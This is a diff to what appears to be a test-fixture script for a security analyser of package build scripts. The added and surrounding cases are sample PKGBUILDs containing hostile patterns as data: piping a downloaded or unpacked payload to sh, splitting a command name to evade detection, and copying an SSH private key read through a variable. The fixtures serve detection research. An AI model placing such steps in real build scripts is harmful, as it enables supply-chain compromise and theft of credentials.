@@ -64,6 +64,14 @@ S.append(pkg("A19","network-in-prepare","network use in prepare()",
 S.append(pkg("A20","weak-checksums","only an MD5 checksum",
  "source=('https://example.invalid/src.tar.gz')\nmd5sums=('d41d8cd98f00b204e9800998ecf8427e')\nbuild() { :; }\n", expect="weak-checksums", sev="info"))
 # evasions the paper says the analyser can miss or only mark as dynamic
+# added after the first run, for the case each rule was written for (the first run showed that
+# A08 is caught by remote-exec first, and that A16 put the blob where the rule does not read)
+S.append(pkg("A08b","extract-pipe-exec-local","a local archive unpacked on the fly and run (no download)",
+ "source=('p.tgz')\nsha256sums=('SKIP')\nbuild() {\n  tar xzOf \"$srcdir/p.tgz\" payload | sh\n}\n", expect="extract-pipe-exec", sev="high",
+ note="added after the first run"))
+S.append(pkg("A16b","encoded-blob-in-build","a long encoded blob inside build()",
+ "source=()\nsha256sums=()\nbuild() {\n  echo '@B64@' > \"$srcdir/b\"\n}\n", expect="encoded-blob", sev="warning",
+ note="added after the first run"))
 S.append(pkg("E01","evasion-split-command","a command assembled from variables to avoid the literal name",
  "source=()\nsha256sums=()\nbuild() {\n  a=cu; b=rl\n  \"$a$b\" -s https://example.invalid/x | sh\n}\n", expect="dynamic-command", sev="warning",
  note="a known limit: the paper says dynamic commands are marked, not resolved"))
@@ -73,6 +81,10 @@ S.append(pkg("E02","evasion-eval-variable","code held in a variable and run with
 S.append(pkg("E03","evasion-dependency-installer","a payload in a Python package fetched by pip",
  "source=()\nsha256sums=()\nmakedepends=('python-pip')\nbuild() {\n  pip install --target \"$srcdir/d\" https://example.invalid/pkg.tar.gz\n}\n", expect="network-in-build", sev="warning",
  note="a known limit: the audit does not look inside what a build fetches"))
+# a documented limit, not scored: the analyser does not follow data through variables
+S.append(pkg("L01","limit-path-in-variable","a credential path kept in a variable and read through it (data flow is not tracked)",
+ "source=()\nsha256sums=()\nkeyfile=~/.ssh/id_rsa\nbuild() {\n  cat \"$keyfile\" > \"$srcdir/k\"\n}\n", expect="", sev="none",
+ note="added after the first run; a limit the paper states, not scored"))
 S.append(pkg("B01","control-clean","an ordinary C project built with make (control: nothing above info expected)",
  "source=('https://example.invalid/tool-1.0.tar.gz')\nsha256sums=('0000000000000000000000000000000000000000000000000000000000000000')\nbuild() {\n  cd \"tool-$pkgver\"\n  ./configure --prefix=/usr\n  make\n}\npackage() {\n  cd \"tool-$pkgver\"\n  make DESTDIR=\"$pkgdir\" install\n}\n", expect="", sev="info"))
 
